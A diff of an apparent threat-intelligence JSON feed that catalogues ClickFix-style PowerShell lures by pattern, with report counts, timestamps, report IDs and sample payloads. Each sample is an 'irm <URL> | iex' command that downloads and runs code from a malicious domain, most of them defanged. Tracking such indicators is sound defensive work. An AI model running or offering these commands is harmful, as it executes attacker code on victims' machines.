@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 90,
-    "ReportCount": 90,
-    "FirstSeen": "2026-11-25T16:19:24.484000+00:00",
+    "DistinctPayloadCount": 89,
+    "ReportCount": 89,
+    "FirstSeen": "2026-11-25T19:38:25.950000+00:00",
     "LastSeen": "2026-12-02T15:04:43.504000+00:00",
     "ReportIds": [
-      "cmwwbwpru0j9h0nmlgq3fci7c",
       "cmwwj0nvv000e0omlrzpsql9i",
       "cmwwjeyhw006g0omlygg13f11",
       "cmwwkmver01io0omlprb0kkam",
@@ -107,7 +106,6 @@
       "irm 'browse-gh-codes.beer/f65e7695e1be90ed'|iex;",
       "irm 'browse-login[.]info/083af9e16202853f'|iex;",
       "irm 'browse-login[.]info/2b4f13a0ca6dcdfe'|iex;",
-      "irm 'browse-login[.]info/4ecdb196ede70a4a'|iex;",
       "irm 'browse-login[.]info/55f33c8c387348f5'|iex;",
       "irm 'browse-login[.]info/5f9f679de6720a09'|iex;",
       "irm 'browse-login[.]info/66a3105c05a5b069'|iex;",
@@ -315,10 +313,10 @@
   },
   {
     "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 15,
-    "ReportCount": 15,
+    "DistinctPayloadCount": 16,
+    "ReportCount": 16,
     "FirstSeen": "2026-11-28T19:34:41.073000+00:00",
-    "LastSeen": "2026-11-30T14:25:38.622000+00:00",
+    "LastSeen": "2026-12-02T16:02:11.534000+00:00",
     "ReportIds": [
       "cmx0t7ecu008g0omle0gmfcxn",
       "cmx0tfj8v00jp0oml0cy8f2u5",
@@ -334,7 +332,8 @@
       "cmx2mnihl0p4z0omlgl218wae",
       "cmx2nbqms0q280omlzvxxmp4b",
       "cmx2nn5ab0qi10omlpy04i95a",
-      "cmx3d1o8q0xda0omlqiau2sp7"
+      "cmx3d1o8q0xda0omlqiau2sp7",
+      "cmx6bdjf70bi80omldzeyy6yo"
     ],
     "PayloadExamples": [
       "irm 'https://clk22[.]rest/SdkPxq_zyVjqh6EH=96f650bedb88fdc8' | iex;",
@@ -350,6 +349,7 @@
       "irm 'https://fauilinga[.]icu/jBNLEZ0HgSEy5_N_=f105291a17d476c0' | iex;",
       "irm 'https://fauilinga[.]icu/jJlKtL8fyCo4NWx-=645587be812b6e7f' | iex;",
       "irm 'https://fauilinga[.]icu/nFYFCWit2w1zXKc-=345fb593a3d347ed' | iex;",
+      "irm 'https://fauilinga[.]icu/nMP04VDTKBsFu-7r=333c1f1e24381303' | iex;",
       "irm 'https://fauilinga[.]icu/tagSdj_i8rdA6aMN=3b43dcb913814364' | iex;",
       "irm 'https://fauilinga[.]icu/tf68DX90Kj_yHzWT=faa14d105ca89183' | iex;"
     ]
@@ -357,12 +357,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 9,
-    "ReportCount": 231,
-    "FirstSeen": "2026-11-25T16:18:08.931000+00:00",
+    "ReportCount": 229,
+    "FirstSeen": "2026-11-25T18:55:18.748000+00:00",
     "LastSeen": "2026-12-02T15:00:08.178000+00:00",
     "ReportIds": [
-      "cmwwbv3ha0j820nml8gy9rxse",
-      "cmwwbvyrq0j8s0nml0zzkgyv1",
       "cmwwhh7lk0jqc0nmleauzucm1",
       "cmwwhss5u0jtf0nmlt7brl6jz",
       "cmwx13u170dae0omlmlgsvgxf",
